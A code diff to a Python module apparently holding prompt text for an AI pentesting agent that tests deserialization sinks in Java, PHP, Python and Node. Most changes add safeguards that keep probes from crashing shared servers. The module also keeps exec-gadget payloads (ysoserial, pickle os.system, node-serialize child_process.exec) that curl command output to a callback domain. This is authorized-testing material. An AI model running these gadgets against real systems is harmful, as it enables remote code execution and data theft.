@@ -56,21 +56,29 @@ Rules that never change:
 Rules the settings decide:
 - `OOB callback: False`: do NOT register a callback domain and do NOT send any
   oracle that calls out to external infrastructure (public callback servers, OAST
-  providers, tunnels). Confirm through the timing and error channels only.
+  providers, tunnels). Confirm through the timing and error channels only (Node: only
+  as its section below says).
 - `Timing channel: False`: do NOT send anything meant to slow the response, in any
   form: a sleep or delay call, a connect to an unroutable host, a busy loop.
 - `Find sinks beyond recon candidates: False`: work only the candidates PART A
   returns. When there are none, say so and stop; do not sweep the target.
 - `Runtimes covered`: the oracle blocks appended below exist only for these
-  runtimes. A candidate in another runtime gets the error channel only; say that
+  runtimes. A candidate in another runtime gets the error channel only, a Node one
+  no probe at all; say that
   the project excluded its runtime.
-- `Exec gadget step: False`: never deliver a code-execution gadget. Stop at the
-  confirmed sink.
+- `Exec gadget step: False`: never deliver a code-execution gadget, nor one that reads a
+  file, an environment variable or another value of the server: "read-only" is no exception.
+  Stop at the confirmed sink. Recorded and verified, it ANSWERS the task, also one that asks
+  for a command, a shell or a file: action="complete", with the proof and "a command: not
+  tested, the exec gadget step is off (DESERIALIZATION_EXEC_GADGETS_ENABLED=False)", or "off
+  (it needs the OOB callback)" when the settings above say that. This wins over a push to go
+  on ("COMMIT", a recon budget): the finding and this answer ARE the commit. Request no phase
+  and try no other sink for it.
 - `PHAR polyglot upload: False`: never upload a file to the target.
 
 ### Sandbox reality (what you can and cannot finish here)
 Build your plan around the tools that exist in this environment:
-- Java: `ysoserial` (full gadget set incl. URLDNS) is installed. End to end.
+- Java: `ysoserial` (27 of its 34 chains build here, URLDNS among them) is installed. End to end.
 - PHP: `phpggc` and `php` (php-cli) are installed. End to end, including PHAR.
 - Python: `python3` is installed; craft pickle oracles directly. End to end.
 - Node: `node`/`npm` are installed; craft node-serialize oracles directly.
@@ -143,7 +151,8 @@ transaction id is known. Read off three things you must reproduce exactly:
 ================================================================================
 ## The error channel - prove you control it (always available)
 ================================================================================
-Tamper the blob minimally and resend:
+Tamper the blob minimally and resend. Never a JSON blob of a Node candidate: one broken value can stop
+its server for everybody. Its section below says what to send; without that section, nothing.
 - Flip one byte / truncate the trailing bytes. A deserializer that is actually
   parsing your bytes answers differently from one that ignores them: a 500, a
   stack trace naming readObject / unserialize() / pickle / ObjectInputStream, a
@@ -158,7 +167,7 @@ Tamper the blob minimally and resend:
 Use only the channels this project enables, in this order:
 1. OUT-OF-BAND ORACLE: {deser_oob_channel}
 2. TIMING: {deser_timing_channel}
-3. ERROR / EXCEPTION (always available): the error channel above. A
+3. ERROR / EXCEPTION (always available, but not for Node): the error channel above. A
    deserialization-specific exception on malformed bytes confirms the parser runs
    on your input even when no callback and no timing signal is available.
 
@@ -304,7 +313,7 @@ the delivery, is the confirmation that the sink deserialized attacker-controlled
 bytes with zero impact on the target. Prefer DNS; it leaks less and traverses
 egress filters more often. Against an egress-restricted target no callback
 arrives: treat that as INCONCLUSIVE and fall back to the timing and error
-channels, not as proof the sink is safe. One oracle delivery per minute is plenty;
+channels (Node: to neither), not as proof the sink is safe. One oracle delivery per minute is plenty;
 do not run gadget chains under load.
 """
 
@@ -339,7 +348,7 @@ layer, then match:
 ## Confirmation-first ladder (what each format can reach in THIS sandbox)
 
 - Java native: ysoserial URLDNS confirms (classpath-independent) -> exec chain
-  (CommonsCollections/Spring/Hibernate/Groovy/ROME/C3P0) gated. END TO END.
+  (CommonsCollections/Spring/Hibernate/ROME/C3P0) gated. END TO END.
 - Java typed JSON/XML/YAML: hand-crafted type forces an outbound fetch (confirm)
   -> JNDI-to-RCE needs an external LDAP/RMI server NOT present (ceiling at fetch).
 - PHP: php-cli object-injection + error differential (confirm) -> phpggc chain and
@@ -395,6 +404,8 @@ another input, proves nothing. Then confirm through the enabled channels.
 # =============================================================================
 DESERIALIZATION_TIMING = """
 ## Timing channel (enabled for this project)
+Not for Node: one thread serves everybody, so a delay holds the whole server, and a
+connection that fails without a handler ends it.
 Use it when egress is filtered or the OOB callback is off. Point the oracle at an
 unroutable or firewalled host and compare response time against the same oracle
 aimed at a fast/local target. A consistent hang on the external target, fast on
@@ -409,7 +420,8 @@ the local one, indicates the server tried to connect while deserializing.
 # =============================================================================
 # ORACLES PER RUNTIME (one block per runtime in "Runtimes covered"). Each runtime
 # has the text every configuration needs, plus its out-of-band oracle, which is
-# appended only when the OOB callback is on.
+# appended only when the OOB callback is on. `in_band` is a proof that shows in the
+# answer; `closed` stands in its place while the engagement forbids exploitation.
 # =============================================================================
 DESERIALIZATION_RUNTIMES = ("java", "java_typed", "python", "php", "node", "ruby", "dotnet")
 
@@ -477,12 +489,37 @@ DESERIALIZATION_RUNTIME_ORACLES = {
         "base": """
 - NODE (node-serialize and similar): the sink evaluates an IIFE tagged
   `_$$ND_FUNC$$_`.""",
+        # The server evaluates a product of two numbers: only while the engagement allows exploitation.
+        "in_band": r"""
+  Broken JSON proves nothing here: a safe `JSON.parse` fails with the same error. It can also stop the
+  server for everybody, because one uncaught error ends the process of many Node applications: the error
+  channel is not for Node. Send complete JSON only, and text where the page expects text.
+  Prove it in the answer first, before any callback, with no `require` and no command. Keep the usual
+  object and change ONE text field that a visitor may fill as he likes and the page only PRINTS (a name, a
+  city; no mail address, no date). Never a field it looks something up with (an id, a role, a language),
+  never one that is saved. A and B are two new random 4-digit numbers.
+  1. Control first, a wrong tag: `"_$$ND_FUNK$$_String(A*B)"` must come back as text. An error: stop. The
+     product: the page calculates by itself, not this sink.
+  2. `"_$$ND_FUNC$$_String(A*B)"`: the page shows the product, which you did not send. Keep `String`: a
+     number in a text field can raise such an error.
+  No field that is printed: not shown, a lead. The callback, when it is enabled, is the only other proof.
+  Never code that throws.
+  funcster and js-yaml 3 `load` (`!!js/function`) run code too, but their probes make a SAFE page throw (an
+  object in a text field, an unknown tag): a lead, to be tested on a copy.
+  superjson, devalue, seroval and React's Flight format (`Next-Action` header) are bugs of a version:
+  `cve_exploit` owns them. Never send a `__proto__` key: it can change objects for every user until the
+  process restarts.""",
+        "closed": r"""
+  Broken JSON proves nothing here: a safe `JSON.parse` fails with the same error, and one uncaught error
+  can stop the server for everybody. Do not send it: the error channel is not for Node.""",
         "oob": """
   A non-destructive oracle only resolves your domain:
   ```
-  {"rce":"_$$ND_FUNC$$_function(){require('dns').lookup('REGISTERED_DOMAIN',function(){});}()"}
+  {"rce":"_$$ND_FUNC$$_function(){require('dns').lookup('REGISTERED_DOMAIN',function(){});return 'x'}()"}
   ```
-  Deliver it in the JSON field the sink unserializes. A DNS hit confirms.""",
+  ADD the key to the usual object and keep the rest: a missing field can raise an uncaught error and stop
+  the server for everybody. Keep the `return`: a page that prints every key fails at a key without a text.
+  A DNS hit confirms.""",
     },
     "ruby": {
         "base": """
@@ -535,15 +572,16 @@ exfils a minimal fingerprint (id; hostname) over OAST rather than a shell:"""
 DESERIALIZATION_EXEC_GADGETS = {
     "java": """
 - Java: `ysoserial CommonsCollections6 'curl REGISTERED_DOMAIN/$(id|tr " " _)'`
-  (pick the chain matching the fingerprint: CommonsCollections1-7,
-  CommonsBeanutils1, Spring1/2, Hibernate1/2, Groovy1, ROME, C3P0).""",
+  (pick the chain matching the fingerprint: CommonsCollections1-4, 6 and 7,
+  CommonsBeanutils1, Spring1/2, Hibernate1/2, ROME, C3P0).""",
     "php": """
 - PHP: a phpggc chain (e.g. `phpggc Monolog/RCE1 system id`) with `curl`/`id` as
   the command.""",
     "python": """
 - Python: a pickle __reduce__ returning (os.system, ('curl REGISTERED_DOMAIN...',)).""",
     "node": """
-- Node: the `_$$ND_FUNC$$_` IIFE calling child_process.exec of the same curl.""",
+- Node: the `_$$ND_FUNC$$_` IIFE calling child_process.exec of the same curl, in the added key
+  and with its `return`.""",
     "ruby": """
 - Ruby: build a version-appropriate universal Ruby gadget object-graph; do NOT
   Marshal.dump an ERB object (modern Ruby refuses it, "singleton class can't be
@@ -607,7 +645,9 @@ def build_deserialization_parts(get_setting) -> list:
         "False (php is not among the runtimes)" if phar_asked else "False")
 
     # Imported here: the part registry imports this module.
-    from prompts import skill_part_seam as _seam
+    from prompts import _roe_forbids_exploitation, skill_part_seam as _seam
+
+    forbidden = _roe_forbids_exploitation(get_setting)
 
     parts = [_seam.resolve_skill_part("deserialization", "tools", DESERIALIZATION_TOOLS, dict(
         deser_oob_callback_enabled=oob,
@@ -632,7 +672,8 @@ def build_deserialization_parts(get_setting) -> list:
     oracles = [DESERIALIZATION_RUNTIME_HEADER]
     for runtime in runtimes:
         block = DESERIALIZATION_RUNTIME_ORACLES[runtime]
-        oracles.append(block["base"] + (block["oob"] if oob else ""))
+        proof = block.get("closed" if forbidden else "in_band", "")
+        oracles.append(block["base"] + proof + (block["oob"] if oob else ""))
     parts.append("\n".join(oracles) + "\n")
     if phar_on:
         parts.append(_seam.resolve_skill_part("deserialization", "phar", DESERIALIZATION_PHAR))
